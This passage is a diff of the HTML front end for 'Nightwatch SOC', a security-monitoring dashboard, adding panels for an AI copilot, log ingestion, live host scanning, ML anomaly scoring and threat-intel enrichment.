@@ -1,190 +1,1303 @@
-<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Nightwatch SOC — Mini SIEM & Incident Response</title><script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.3/dist/chart.umd.min.js"></script><style>
-:root{--bg:#17231c;--panel:#24352a;--panel2:#31452f;--line:#52664a;--text:#f1f1f1;--muted:#a2a2a2;--cyan:#55d69a;--red:#ff5d6c;--amber:#f6bd55;--green:#55d69a;--purple:#f6bd55}*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--text);font:14px Inter,ui-sans-serif,system-ui,-apple-system,sans-serif}.shell{display:flex;min-height:100vh}.sidebar{width:252px;background:#1d2b23;border-right:1px solid var(--line);padding:24px 16px;position:fixed;inset:0 auto 0 0}.brand{display:flex;gap:12px;align-items:center;margin:0 12px 34px}.brandmark{width:32px;height:32px;background:linear-gradient(135deg,var(--green),var(--amber));border-radius:9px;display:grid;place-items:center;color:#111111;font-weight:900}.brand strong{display:block;letter-spacing:.08em;font-size:14px}.brand span{color:var(--muted);font-size:11px}.nav-label{color:#a8ba9f;text-transform:uppercase;font-size:10px;letter-spacing:.15em;margin:20px 12px 8px}.nav button{width:100%;text-align:left;color:#d1ddcb;background:none;border:0;padding:11px 12px;border-radius:8px;cursor:pointer}.nav button:hover,.nav button.active{background:#3b5137;color:#fff}.nav button.active{box-shadow:inset 2px 0 var(--green);color:var(--green)}main{margin-left:252px;width:calc(100% - 252px);padding:24px 34px 50px}.top{display:flex;justify-content:space-between;align-items:center;margin-bottom:28px}.crumb{color:var(--muted);font-size:12px}.top h1{font-size:25px;margin:7px 0 0}.actions{display:flex;gap:10px;align-items:center}.pill{border:1px solid var(--line);background:var(--panel);color:var(--muted);padding:9px 13px;border-radius:8px;font-size:12px}.btn{border:0;background:var(--green);color:#0b0b0b;padding:10px 14px;border-radius:7px;font-weight:700;cursor:pointer}.btn.secondary{background:var(--panel2);border:1px solid var(--line);color:var(--text)}.grid{display:grid;grid-template-columns:repeat(6,1fr);gap:13px}.stat,.panel{background:var(--panel);border:1px solid var(--line);border-radius:10px}.stat{padding:16px;min-height:105px}.stat .label{color:var(--muted);font-size:11px;text-transform:uppercase;letter-spacing:.07em}.stat .number{font-size:27px;font-weight:750;margin-top:13px}.stat .delta{font-size:11px;color:var(--green);float:right;margin-top:-10px}.danger{color:var(--red)}.warning{color:var(--amber)}.charts{display:grid;grid-template-columns:2fr 1fr 1fr;gap:14px;margin-top:14px}.panel{padding:18px}.panel h2{font-size:14px;margin:0 0 16px}.panel h2 small{float:right;color:var(--muted);font-weight:400}.chartbox{height:220px}.lower{display:grid;grid-template-columns:1.5fr 1fr;gap:14px;margin-top:14px}.tablewrap{overflow:auto}table{width:100%;border-collapse:collapse}th{text-align:left;color:#9aaa92;text-transform:uppercase;font-size:10px;letter-spacing:.08em;font-weight:600;padding:10px 8px;border-bottom:1px solid var(--line)}td{padding:13px 8px;border-bottom:1px solid #4a6044;white-space:nowrap}tr:hover{background:#354934}.sev,.status{padding:4px 7px;border-radius:4px;font-size:10px;font-weight:800;letter-spacing:.04em}.CRITICAL{color:#ff8994;background:#3a1720}.HIGH{color:#ffae92;background:#382218}.MEDIUM{color:#ffd47c;background:#382d16}.LOW{color:#76e7b2;background:#123326}.status{color:var(--green);background:#123326}.status.Resolved,.status.Closed{color:var(--green);background:#123326}.ip{color:var(--green);font-family:ui-monospace,monospace}.timeline{display:flex;gap:0;margin-top:24px}.step{flex:1;border-top:2px solid #61765a;position:relative;padding:14px 5px 0;color:var(--muted);font-size:11px}.step:before{content:'';position:absolute;top:-6px;left:0;width:10px;height:10px;border:2px solid var(--green);background:var(--panel);border-radius:50%}.step.done{border-color:var(--green);color:#e8e8e8}.empty{color:var(--muted);padding:24px;text-align:center}.view{display:none}.view.active{display:block}.toolbar{display:flex;gap:8px;margin-bottom:14px}.toolbar input,.toolbar select{background:var(--panel);border:1px solid var(--line);color:var(--text);padding:10px;border-radius:7px}.toast{position:fixed;right:20px;bottom:20px;background:#245037;border:1px solid var(--green);padding:13px 16px;border-radius:8px;display:none;z-index:999}@media(max-width:1100px){.grid{grid-template-columns:repeat(3,1fr)}.charts,.lower{grid-template-columns:1fr 1fr}.charts .wide{grid-column:1/-1}}@media(max-width:720px){.sidebar{width:60px;padding:18px 8px}.brand div:not(.brandmark),.nav button span,.nav-label{display:none}.brand{margin:0 6px 25px}.nav button{text-align:center}.sidebar+.content main,main{margin-left:60px;width:calc(100% - 60px);padding:18px}.grid{grid-template-columns:repeat(2,1fr)}.charts,.lower{grid-template-columns:1fr}.top{align-items:flex-start;gap:10px}.actions .pill{display:none}}
-</style></head><body><div class="shell"><aside class="sidebar"><div class="brand"><div class="brandmark">N</div><div><strong>NIGHTWATCH</strong><span>SOC COMMAND CENTER</span></div></div><nav class="nav"><div class="nav-label">Monitor</div><button class="active" data-view="dashboard">◈ <span>Dashboard</span></button><button data-view="alerts">△ <span>Alerts</span></button><button data-view="events">≡ <span>Events</span></button><button data-view="incidents">⊙ <span>Incidents</span></button><div class="nav-label">Investigate</div><button data-view="rules">⌘ <span>Detection Rules</span></button><button data-view="intel">◎ <span>Threat Intelligence</span></button><button data-view="mitre">▦ <span>MITRE ATT&CK</span></button><button data-view="hosts">▣ <span>Hosts</span></button><div class="nav-label">Manage</div><button data-view="reports">▤ <span>Reports</span></button><button data-view="settings">⚙ <span>Settings</span></button></nav></aside><div class="content"><main><header class="top"><div><div class="crumb">OPERATIONS / <span id="view-label">OVERVIEW</span></div><h1 id="title">Security overview</h1></div><div class="actions"><span class="pill" id="env-pill">● Environment: Local lab</span><button class="btn" onclick="simulate('brute_force')">＋ Simulate telemetry</button></div></header><section id="dashboard" class="view active"><div class="grid"><div class="stat"><div class="label">Total events</div><div class="number" id="events">—</div><div class="delta">↑ 18.4%</div></div><div class="stat"><div class="label">Active alerts</div><div class="number danger" id="alerts">—</div><div class="delta">last 24 hours</div></div><div class="stat"><div class="label">Critical alerts</div><div class="number danger" id="critical">—</div></div><div class="stat"><div class="label">High severity</div><div class="number warning" id="high">—</div></div><div class="stat"><div class="label">Open incidents</div><div class="number" id="incidents">—</div></div><div class="stat"><div class="label">Affected hosts</div><div class="number" id="hosts">—</div></div></div><div class="charts"><div class="panel wide"><h2>Alert activity <small>LAST 24 HOURS</small></h2><div class="chartbox"><canvas id="trend"></canvas></div></div><div class="panel"><h2>Severity mix</h2><div class="chartbox"><canvas id="severity"></canvas></div></div><div class="panel"><h2>Attack types</h2><div class="chartbox"><canvas id="attacks"></canvas></div></div></div><div class="lower"><div class="panel"><h2>Recent alerts <small><a href="#" onclick="show('alerts');return false">VIEW ALL →</a></small></h2><div class="tablewrap"><table><thead><tr><th>Severity</th><th>Detection</th><th>Source</th><th>Host</th><th>Status</th></tr></thead><tbody id="recent"></tbody></table></div></div><div class="panel"><h2>Incident response</h2><div class="timeline"><div class="step done">Attack detected</div><div class="step done">Alert generated</div><div class="step done">Investigation</div><div class="step">Containment</div><div class="step">Recovery</div></div><p style="color:var(--muted);margin-top:25px">Analysts have <b style="color:#fff">3 active investigations</b> requiring attention.</p></div></div></section><section id="alerts" class="view"><div class="panel"><div class="toolbar"><input placeholder="Search alerts…" oninput="filterTable(this,'alerts-table')"><select onchange="filterTable(this,'alerts-table')"><option value="">All severities</option><option>CRITICAL</option><option>HIGH</option><option>MEDIUM</option></select></div><div class="tablewrap"><table><thead><tr><th>Severity</th><th>Detection</th><th>MITRE</th><th>Source / user</th><th>Host</th><th>Time</th><th>Status</th></tr></thead><tbody id="alerts-table"></tbody></table></div></div></section><section id="events" class="view"><div class="panel"><div class="toolbar"><input placeholder="Filter IP, user, host, message…" oninput="loadEvents(this.value)"></div><div class="tablewrap"><table><thead><tr><th>Time</th><th>Event type</th><th>Action</th><th>Source</th><th>User</th><th>Host</th><th>Message</th></tr></thead><tbody id="events-table"></tbody></table></div></div></section><section id="incidents" class="view"><div class="panel"><h2>Incident queue <button class="btn" style="float:right" onclick="createIncident()">＋ New incident</button></h2><div class="tablewrap"><table><thead><tr><th>Incident</th><th>Severity</th><th>Status</th><th>Source</th><th>Host</th><th>Updated</th></tr></thead><tbody id="incident-table"></tbody></table></div></div></section><section id="rules" class="view"><div class="panel"><h2>Detection-as-code coverage</h2><div class="tablewrap"><table><thead><tr><th>Rule</th><th>Detection</th><th>Severity</th><th>MITRE</th><th>Description</th><th>State</th></tr></thead><tbody id="rules-table"></tbody></table></div></div></section><section id="intel" class="view"><div class="panel"><div class="toolbar"><input placeholder="Search IP, domain, URL, hash…" oninput="loadIntel(this.value)"></div><div class="tablewrap"><table><thead><tr><th>Indicator</th><th>Type</th><th>Reputation</th><th>Risk</th><th>First seen</th><th>Related alerts</th><th>Context</th></tr></thead><tbody id="intel-table"></tbody></table></div></div></section><section id="mitre" class="view"><div class="panel"><h2>MITRE ATT&CK technique coverage</h2><div class="tablewrap"><table><thead><tr><th>Technique ID</th><th>Technique</th><th>Detection count</th><th>Related alerts</th></tr></thead><tbody id="mitre-table"></tbody></table></div></div></section><section id="hosts" class="view"><div class="panel"><h2>Affected hosts</h2><p class="empty">Host risk inventory is populated from normalized events. Use Events to pivot from a host into its activity timeline.</p></div></section><section id="reports" class="view"><div class="panel"><h2>Incident report workspace</h2><p>Generate an analyst-ready report from an incident containing timeline, evidence, IOCs, ATT&amp;CK mapping, findings, and response actions.</p><button class="btn" onclick="window.print()">Export report view</button></div></section><section id="settings" class="view"><div class="panel"><h2>Detection settings</h2><p class="empty">Local lab mode · SQLite persistence · API keys are not required. Thresholds are stored with each detection rule and can be extended through the API.</p></div></section></main></div></div><div class="toast" id="toast"></div><script>
-const $=id=>document.getElementById(id);let charts={};const esc=s=>String(s??'').replace(/[&<>"']/g,m=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]));const sev=s=>`<span class="sev ${s}">${esc(s)}</span>`;const status=s=>`<span class="status ${s}">${esc(s)}</span>`;
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Nightwatch SOC — AI SIEM &amp; Incident Response Platform</title>
+  <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.3/dist/chart.umd.min.js"></script>
+  <style>
+    :root {
+      --bg: #08120e;
+      --bg-side: #0d1a14;
+      --panel: #11221b;
+      --panel2: #172d23;
+      --line: #274738;
+      --text: #eef5f0;
+      --muted: #93ab9d;
+      --green: #3ee097;
+      --amber: #f6bd55;
+      --red: #ff5d6c;
+      --blue: #58b4ff;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      background: radial-gradient(circle at 20% 0%, #10261d 0%, var(--bg) 55%);
+      color: var(--text);
+      font: 14px/1.5 Inter, ui-sans-serif, system-ui, -apple-system, sans-serif;
+    }
+    .shell { display: flex; min-height: 100vh; }
+    .sidebar {
+      width: 256px;
+      background: var(--bg-side);
+      border-right: 1px solid var(--line);
+      padding: 20px 14px;
+      position: fixed;
+      inset: 0 auto 0 0;
+      overflow-y: auto;
+      z-index: 20;
+    }
+    .brand { display: flex; gap: 12px; align-items: center; margin: 0 8px 24px; }
+    .brandmark {
+      width: 34px; height: 34px;
+      background: linear-gradient(135deg, var(--green), var(--amber));
+      border-radius: 9px;
+      display: grid; place-items: center;
+      color: #08120e; font-weight: 900; font-size: 16px;
+    }
+    .brand strong { display: block; letter-spacing: .09em; font-size: 13.5px; }
+    .brand span { color: var(--muted); font-size: 10.5px; letter-spacing: .06em; }
+    .nav-label {
+      color: #779484; text-transform: uppercase;
+      font-size: 10px; letter-spacing: .14em; margin: 16px 10px 6px; font-weight: 700;
+    }
+    .nav button {
+      width: 100%; text-align: left; color: #c7d9ce;
+      background: none; border: 0; padding: 9.5px 11px; border-radius: 8px;
+      cursor: pointer; font-size: 13px; display: flex; align-items: center; gap: 8px;
+      transition: background .15s, color .15s;
+    }
+    .nav button:hover { background: #183226; color: #fff; }
+    .nav button.active {
+      background: #1d3c2e; color: var(--green);
+      box-shadow: inset 3px 0 0 var(--green); font-weight: 600;
+    }
+    .ai-badge-pill {
+      margin: 18px 8px 0;
+      padding: 10px 12px;
+      border-radius: 9px;
+      background: rgba(62, 224, 151, 0.08);
+      border: 1px solid rgba(62, 224, 151, 0.25);
+      font-size: 11px; color: var(--muted);
+    }
+    .ai-badge-pill strong { display: block; color: var(--green); font-size: 11.5px; margin-bottom: 2px; }
+    .content { flex: 1; min-width: 0; margin-left: 256px; }
+    main { width: 100%; padding: 22px 26px 56px; }
+    .top {
+      display: flex; justify-content: space-between; align-items: center;
+      gap: 14px; flex-wrap: wrap; margin-bottom: 22px;
+    }
+    .crumb { color: var(--muted); font-size: 11px; letter-spacing: .12em; font-family: var(--mono); }
+    .top h1 { font-size: 24px; margin: 4px 0 0; }
+    .actions { display: flex; gap: 8px; align-items: center; flex-wrap: wrap; }
+    .pill {
+      border: 1px solid var(--line); background: var(--panel);
+      color: #cde3d6; padding: 8px 12px; border-radius: 8px; font-size: 12px;
+    }
+    .btn {
+      border: 0; background: var(--green); color: #07130d;
+      padding: 8.5px 13px; border-radius: 7px; font-weight: 700;
+      font-size: 12.5px; cursor: pointer; transition: opacity .15s;
+    }
+    .btn:hover { opacity: .9; }
+    .btn.amber { background: var(--amber); color: #161004; }
+    .btn.secondary {
+      background: var(--panel2); border: 1px solid var(--line); color: var(--text);
+    }
+    .btn.sm { padding: 5px 9px; font-size: 11.5px; }
+    .grid { display: grid; grid-template-columns: repeat(6, minmax(0, 1fr)); gap: 12px; }
+    .stat, .panel {
+      background: var(--panel); border: 1px solid var(--line); border-radius: 10px; min-width: 0;
+    }
+    .stat { padding: 14px 15px; min-height: 98px; }
+    .stat .label { color: var(--muted); font-size: 10.5px; text-transform: uppercase; letter-spacing: .07em; }
+    .stat .number { font-size: 26px; font-weight: 800; margin-top: 10px; }
+    .stat .delta { font-size: 11px; color: var(--green); margin-top: 2px; }
+    .danger { color: var(--red); }
+    .warning { color: var(--amber); }
+    .info { color: var(--blue); }
+    .charts { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 13px; margin-top: 13px; }
+    .panel { padding: 17px; }
+    .panel h2 {
+      font-size: 14px; margin: 0 0 14px; display: flex; justify-content: space-between;
+      align-items: center; gap: 10px; flex-wrap: wrap;
+    }
+    .panel h2 small { color: var(--muted); font-weight: 400; font-size: 11.5px; }
+    .chartbox { height: 210px; position: relative; }
+    .lower { display: grid; grid-template-columns: 1.45fr 1fr; gap: 13px; margin-top: 13px; }
+    .tablewrap { overflow-x: auto; }
+    table { width: 100%; border-collapse: collapse; }
+    th {
+      text-align: left; color: #89a595; text-transform: uppercase;
+      font-size: 10px; letter-spacing: .08em; font-weight: 700;
+      padding: 9px 8px; border-bottom: 1px solid var(--line);
+    }
+    td { padding: 11px 8px; border-bottom: 1px solid #1e372b; vertical-align: top; }
+    tr:hover { background: #162b22; }
+    .sev, .status, .ml-pill {
+      display: inline-block; padding: 3px 7px; border-radius: 4px;
+      font-size: 10px; font-weight: 800; letter-spacing: .04em;
+    }
+    .CRITICAL { color: #ff949e; background: #3b141c; }
+    .HIGH { color: #ffb38a; background: #3b2214; }
+    .MEDIUM { color: #ffd47c; background: #372c12; }
+    .LOW { color: #76e7b2; background: #103324; }
+    .ml-high { color: #ff949e; background: #3a1720; border: 1px solid #6b2633; }
+    .ml-mid { color: #ffd47c; background: #382d16; border: 1px solid #614d21; }
+    .ml-low { color: #76e7b2; background: #123326; border: 1px solid #1e5940; }
+    .status { color: var(--green); background: #123326; }
+    .status.Investigating { color: var(--amber); background: #362a13; }
+    .status.False\ Positive { color: var(--muted); background: #1f2e27; }
+    .ip { color: var(--green); font-family: var(--mono); font-size: 12px; }
+    .timeline { display: flex; gap: 0; margin-top: 18px; }
+    .step {
+      flex: 1; border-top: 2px solid #355444; position: relative;
+      padding: 13px 4px 0; color: var(--muted); font-size: 11px;
+    }
+    .step:before {
+      content: ''; position: absolute; top: -6px; left: 0;
+      width: 10px; height: 10px; border: 2px solid var(--green);
+      background: var(--panel); border-radius: 50%;
+    }
+    .step.done { border-color: var(--green); color: #eef5f0; }
+    .view { display: none; }
+    .view.active { display: block; }
+    .toolbar { display: flex; gap: 8px; margin-bottom: 13px; flex-wrap: wrap; }
+    .toolbar input, .toolbar select, textarea, .input {
+      background: #0c1813; border: 1px solid var(--line); color: var(--text);
+      padding: 9px 11px; border-radius: 7px; font-family: inherit; font-size: 13px;
+    }
+    textarea { width: 100%; font-family: var(--mono); font-size: 12px; min-height: 165px; resize: vertical; }
+    .two-col { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+    .chip-row { display: flex; gap: 8px; flex-wrap: wrap; margin: 10px 0; }
+    .chip-btn {
+      background: var(--panel2); border: 1px solid var(--line); color: #cde3d6;
+      padding: 6px 10px; border-radius: 999px; font-size: 11.5px; cursor: pointer;
+    }
+    .chip-btn:hover { border-color: var(--green); color: #fff; }
+    .ai-box {
+      background: #0a1611; border: 1px solid var(--line); border-radius: 9px;
+      padding: 14px; margin-top: 12px; line-height: 1.6;
+    }
+    .cmd-box {
+      background: #060e0a; border: 1px solid #264838; border-radius: 7px;
+      padding: 10px 12px; font-family: var(--mono); font-size: 12px;
+      display: flex; justify-content: space-between; align-items: center; gap: 10px; margin-top: 8px;
+    }
+    .cmd-box code { color: var(--green); word-break: break-all; }
+    .risk-bar { width: 100px; height: 7px; border-radius: 999px; background: #1d352a; overflow: hidden; display: inline-block; vertical-align: middle; margin-right: 6px; }
+    .risk-fill { height: 100%; border-radius: 999px; }
+    .modal-bg {
+      position: fixed; inset: 0; background: rgba(4, 10, 7, 0.8);
+      backdrop-filter: blur(4px); display: none; align-items: center;
+      justify-content: center; padding: 18px; z-index: 1000;
+    }
+    .modal-bg.open { display: flex; }
+    .modal {
+      background: var(--panel); border: 1px solid var(--green);
+      border-radius: 12px; max-width: 780px; width: 100%; max-height: 90vh;
+      overflow-y: auto; padding: 22px; box-shadow: 0 24px 60px rgba(0, 0, 0, .75);
+    }
+    .modal-head { display: flex; justify-content: space-between; align-items: flex-start; gap: 12px; border-bottom: 1px solid var(--line); padding-bottom: 12px; }
+    .toast {
+      position: fixed; right: 20px; bottom: 20px;
+      background: #173d2a; border: 1px solid var(--green); color: #fff;
+      padding: 11px 16px; border-radius: 8px; display: none; z-index: 1200;
+    }
+    pre.report-preview {
+      background: #09130e; border: 1px solid var(--line); border-radius: 8px;
+      padding: 14px; font-family: var(--mono); font-size: 12px; white-space: pre-wrap; max-height: 440px; overflow: auto;
+    }
+    @media(max-width: 1220px) {
+      .grid { grid-template-columns: repeat(3, 1fr); }
+      .charts { grid-template-columns: 1fr 1fr; }
+      .lower, .two-col { grid-template-columns: 1fr; }
+    }
+    @media(max-width: 760px) {
+      .sidebar { width: 62px; padding: 14px 7px; }
+      .brand div:not(.brandmark), .nav button span, .nav-label, .ai-badge-pill { display: none; }
+      .nav button { justify-content: center; }
+      .content { margin-left: 62px; }
+      main { padding: 16px; }
+      .grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+      .charts { grid-template-columns: 1fr; }
+      .actions .pill { display: none; }
+    }
+  </style>
+</head>
+<body>
+<div class="shell">
+  <aside class="sidebar">
+    <div class="brand">
+      <div class="brandmark">N</div>
+      <div>
+        <strong>NIGHTWATCH SOC</strong>
+        <span>AI SIEM &amp; IR v2.0</span>
+      </div>
+    </div>
+    <nav class="nav">
+      <div class="nav-label">Monitor</div>
+      <button class="active" data-view="dashboard">◈ <span>Overview</span></button>
+      <button data-view="alerts">△ <span>Alerts &amp; Triage</span></button>
+      <button data-view="events">≡ <span>Event Telemetry</span></button>
+      <button data-view="incidents">⊙ <span>Incidents</span></button>
+
+      <div class="nav-label">AI &amp; Ingestion</div>
+      <button data-view="copilot">🧠 <span>AI SOC Copilot</span></button>
+      <button data-view="ingest">📥 <span>Live Host &amp; Logs</span></button>
+
+      <div class="nav-label">Investigate</div>
+      <button data-view="rules">⌘ <span>Detection Rules</span></button>
+      <button data-view="intel">◎ <span>Threat Intel</span></button>
+      <button data-view="mitre">▦ <span>MITRE ATT&amp;CK</span></button>
+      <button data-view="hosts">▣ <span>Host Risk</span></button>
+
+      <div class="nav-label">Manage</div>
+      <button data-view="reports">▤ <span>IR Reports</span></button>
+      <button data-view="settings">⚙ <span>AI &amp; Engine Setup</span></button>
+    </nav>
+    <div class="ai-badge-pill">
+      <strong id="ai-engine-label">IsolationForest + RAG Ready</strong>
+      <span id="ai-engine-sub">$0 Offline ML · Ollama / BYO Key</span>
+    </div>
+  </aside>
+
+  <div class="content">
+    <main>
+      <header class="top">
+        <div>
+          <div class="crumb">NIGHTWATCH / <span id="view-label">OVERVIEW</span></div>
+          <h1 id="title">Security Operations Overview</h1>
+        </div>
+        <div class="actions">
+          <span class="pill" id="env-pill">● Connecting backend…</span>
+          <button class="btn secondary" onclick="scanLiveHost()">⚡ Live Host Scan</button>
+          <button class="btn amber" onclick="simulate('zero_day_ml')">🧠 Test Zero-Day ML</button>
+          <button class="btn" onclick="simulate('brute_force')">＋ Simulate Drill</button>
+        </div>
+      </header>
+
+      <!-- 1. DASHBOARD -->
+      <section id="dashboard" class="view active">
+        <div class="grid">
+          <div class="stat"><div class="label">Real Events</div><div class="number" id="events">—</div><div class="delta">SQLite / Live stream</div></div>
+          <div class="stat"><div class="label">Open Alerts</div><div class="number danger" id="alerts">—</div><div class="delta">Rule + ML detections</div></div>
+          <div class="stat"><div class="label">Critical</div><div class="number danger" id="critical">—</div></div>
+          <div class="stat"><div class="label">ML Outliers (&ge;70)</div><div class="number warning" id="anomalous">—</div><div class="delta" id="avg-ml">Avg ML: —</div></div>
+          <div class="stat"><div class="label">Open Incidents</div><div class="number info" id="incidents">—</div></div>
+          <div class="stat"><div class="label">Monitored Hosts</div><div class="number" id="hosts-count">—</div></div>
+        </div>
+
+        <div class="charts">
+          <div class="panel"><h2>Alert Timeline <small>LIVE 3H BUCKETS</small></h2><div class="chartbox"><canvas id="trend"></canvas></div></div>
+          <div class="panel"><h2>Severity Mix</h2><div class="chartbox"><canvas id="severity"></canvas></div></div>
+          <div class="panel"><h2>Active Detections</h2><div class="chartbox"><canvas id="attacks"></canvas></div></div>
+          <div class="panel"><h2>ML Anomaly Histogram</h2><div class="chartbox"><canvas id="mlchart"></canvas></div></div>
+        </div>
+
+        <div class="lower">
+          <div class="panel">
+            <h2>Recent Alerts &amp; Instant AI Triage <small><a href="#" style="color:var(--green)" onclick="show('alerts');return false">VIEW ALL →</a></small></h2>
+            <div class="tablewrap">
+              <table>
+                <thead><tr><th>Severity</th><th>Detection</th><th>ML</th><th>Source</th><th>Host</th><th>Triage</th></tr></thead>
+                <tbody id="recent"></tbody>
+              </table>
+            </div>
+          </div>
+          <div class="panel">
+            <h2>Autonomous Response Kill-Chain</h2>
+            <div class="timeline">
+              <div class="step done">Ingest &amp; Parse</div>
+              <div class="step done">YAML + ML Score</div>
+              <div class="step done">MITRE RAG</div>
+              <div class="step">Containment</div>
+              <div class="step">Report</div>
+            </div>
+            <p style="color:var(--muted);margin-top:18px">Every ingested log is scored by both deterministic <b>YAML correlation rules</b> and the unsupervised <b>IsolationForest anomaly detector</b> without paid APIs.</p>
+            <div class="chip-row">
+              <button class="btn secondary sm" onclick="show('copilot')">🧠 Open AI Threat Hunter</button>
+              <button class="btn secondary sm" onclick="show('ingest')">📥 Paste Real Logs</button>
+              <button class="btn secondary sm" onclick="show('reports')">▤ Export IR Report</button>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- 2. ALERTS -->
+      <section id="alerts" class="view">
+        <div class="panel">
+          <h2>Security Alerts <small>Filter, update workflow status, or launch AI Playbook Triage</small></h2>
+          <div class="toolbar">
+            <input placeholder="Search IP, user, detection, evidence…" oninput="filterTable(this,'alerts-table')">
+            <select onchange="filterTable(this,'alerts-table')">
+              <option value="">All severities</option><option>CRITICAL</option><option>HIGH</option><option>MEDIUM</option>
+            </select>
+          </div>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>Severity</th><th>Detection</th><th>MITRE</th><th>ML Risk</th><th>Source / User</th><th>Host</th><th>Status</th><th>AI Action</th></tr></thead>
+              <tbody id="alerts-table"></tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- 3. EVENTS -->
+      <section id="events" class="view">
+        <div class="panel">
+          <h2>Normalized Telemetry Events <small>ECS fields + IsolationForest ML risk &amp; source attribution</small></h2>
+          <div class="toolbar">
+            <input placeholder="Filter IP, user, host, message…" oninput="loadEvents(this.value)">
+          </div>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>Time</th><th>Type</th><th>Source</th><th>ML Score</th><th>Src IP</th><th>User</th><th>Host</th><th>Message</th></tr></thead>
+              <tbody id="events-table"></tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- 4. INCIDENTS -->
+      <section id="incidents" class="view">
+        <div class="panel">
+          <h2>Incident Queue <button class="btn sm" onclick="createIncident()">＋ New Incident</button></h2>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>Incident</th><th>Severity</th><th>Status</th><th>Detection Source</th><th>Host</th><th>Source IP</th><th>Actions</th></tr></thead>
+              <tbody id="incident-table"></tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- 5. AI SOC COPILOT -->
+      <section id="copilot" class="view">
+        <div class="two-col">
+          <div class="panel">
+            <h2>🧠 Autonomous AI SOC Copilot <small>Grounded in live telemetry + TF-IDF MITRE RAG</small></h2>
+            <div class="chip-row">
+              <button class="chip-btn" onclick="askPreset('Show critical alerts and highest risk IPs')">Critical threats summary</button>
+              <button class="chip-btn" onclick="askPreset('Analyze anomalous ML high entropy events')">High-entropy ML outliers</button>
+              <button class="chip-btn" onclick="askPreset('Investigate T1059.001 PowerShell activity')">PowerShell kill-chain</button>
+              <button class="chip-btn" onclick="askPreset('Investigate 185.220.101.4 SQL injection and C2')">Hunt IP 185.220.101.4</button>
+            </div>
+            <div class="toolbar" style="margin-top:8px">
+              <input id="copilot-q" style="flex:1;min-width:220px" placeholder="Ask in natural language (e.g. 'Which hosts have critical alerts or brute force?')" onkeydown="if(event.key==='Enter')askCopilot()">
+              <button class="btn" onclick="askCopilot()">Ask Copilot →</button>
+            </div>
+            <div class="ai-box" id="copilot-answer">
+              Ask a security question above or pick a quick threat-hunting prompt. Queries execute safely against local telemetry + TF-IDF MITRE playbooks (or your free Ollama / Groq / Gemini key if enabled in Settings).
+            </div>
+          </div>
+          <div class="panel">
+            <h2>Grounded Evidence &amp; MITRE Playbooks <small id="copilot-backend-tag">Engine: idle</small></h2>
+            <div id="copilot-evidence" class="ai-box" style="margin-top:0">
+              Matching alerts, correlated events, and NIST containment recommendations will appear here.
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- 6. LIVE COLLECTOR & RAW LOG INGESTION -->
+      <section id="ingest" class="view">
+        <div class="two-col">
+          <div class="panel">
+            <h2>📥 Multi-Format Raw Log Ingestion <small>SSH / Apache-Nginx / JSON / PowerShell / Firewall</small></h2>
+            <div class="chip-row">
+              <button class="chip-btn" onclick="fillSampleLog('ssh')">Sample SSH Brute Force</button>
+              <button class="chip-btn" onclick="fillSampleLog('nginx')">Sample Nginx SQLi</button>
+              <button class="chip-btn" onclick="fillSampleLog('ps')">Sample Encoded PowerShell</button>
+              <button class="chip-btn" onclick="fillSampleLog('exfil')">Sample Insider Exfil</button>
+            </div>
+            <textarea id="raw-logs-input" placeholder="Paste real log lines or load a file below..."></textarea>
+            <div class="toolbar" style="margin-top:10px">
+              <input type="file" id="log-file-input" accept=".log,.txt,.json,.csv" onchange="loadLogFile(this)">
+              <button class="btn" onclick="submitRawLogs()">Parse, Detect &amp; ML Score →</button>
+            </div>
+            <div id="ingest-result" class="ai-box" style="display:none"></div>
+          </div>
+          <div class="panel">
+            <h2>⚡ Live Machine Telemetry Collector (`psutil`) <small>Local Backend Mode</small></h2>
+            <p style="color:var(--muted)">Runs a safe, read-only `psutil` scan of active TCP sockets, listening ports, LOLBin processes, and host OS logs on the machine hosting Nightwatch SOC.</p>
+            <div class="chip-row">
+              <button class="btn" onclick="scanLiveHost()">Run Live Host Scan Now</button>
+              <button class="btn secondary" onclick="simulate('powershell')">Simulate PowerShell Cradle</button>
+              <button class="btn secondary" onclick="simulate('insider_exfil')">Simulate Insider Payroll Exfil</button>
+            </div>
+            <div id="host-scan-box" class="ai-box">
+              Click <b>Run Live Host Scan Now</b> to ingest live local sockets &amp; process telemetry into the SIEM pipeline.
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <!-- 7. DETECTION RULES -->
+      <section id="rules" class="view">
+        <div class="panel">
+          <h2>Detection-as-Code Coverage <small>YAML Rules + Correlation + IsolationForest</small></h2>
+          <div class="tablewrap">
+            <table>
+              <thead><tr><th>Rule ID</th><th>Detection</th><th>Severity</th><th>MITRE</th><th>Description</th><th>State</th></tr></thead>
+              <tbody id="rules-table"></tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- 8. THREAT INTEL -->
+      <section id="intel" class="view">
+        <div class="panel">
+          <h2>Threat Intelligence &amp; Zero-Cost Enrichment <small>RFC1918 Classifier + Free Abuse.ch URLhaus &amp; ip-api Geo/ASN</small></h2>
+          <div class="toolbar">
+            <input placeholder="Filter stored IOCs…" oninput="loadIntel(this.value)">
+            <input id="enrich-ioc-input" style="min-width:240px" placeholder="Enrich IP or Domain (e.g. 45.155.205.233)">
+            <button class="btn" onclick="enrichIoc()">Lookup Free Intel →</button>
+          </div>
